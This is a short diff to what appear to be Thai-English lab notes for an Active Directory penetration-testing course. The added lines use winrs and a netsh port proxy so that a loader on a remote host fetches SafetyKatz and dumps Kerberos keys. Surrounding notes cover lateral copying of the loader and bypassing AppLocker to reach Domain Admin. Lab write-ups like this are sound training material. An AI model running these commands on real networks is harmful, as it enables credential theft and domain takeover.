@@ -26,6 +26,11 @@ echo F | xcopy C:\Users\Public\Loader.exe \\dcorp-mgmt\C$\Users\Public\Loader.ex
 $null | winrs -r:dcorp-mgmt "netsh interface portproxy add v4tov4 listenport=8080 listenaddress=0.0.0.0 connectport=80 connectaddress=172.16.100.68"
 ```
 
+สั่งให้ Loader.exe มาเอาของทื่ studentVM(ผูกพอร์ตไว้) และสั่งให้ dump ทันที
+```powershell
+$null | winrs -r:dcorp-mgmt "cmd /c C:\Users\Public\Loader.exe -path http://127.0.0.1:8080/SafetyKatz.exe sekurlsa::evasive-keys exit"
+```
+
 **• Escalate privilege to DA by abusing derivative local admin through dcorp-adminsrv.On dcorp-adminsrv, tackle application allowlisting using:** 
 	**– Gaps in Applocker rules.** 
 	**– Disable Applocker by modifying GPO applicable to dcorp-adminsrv**
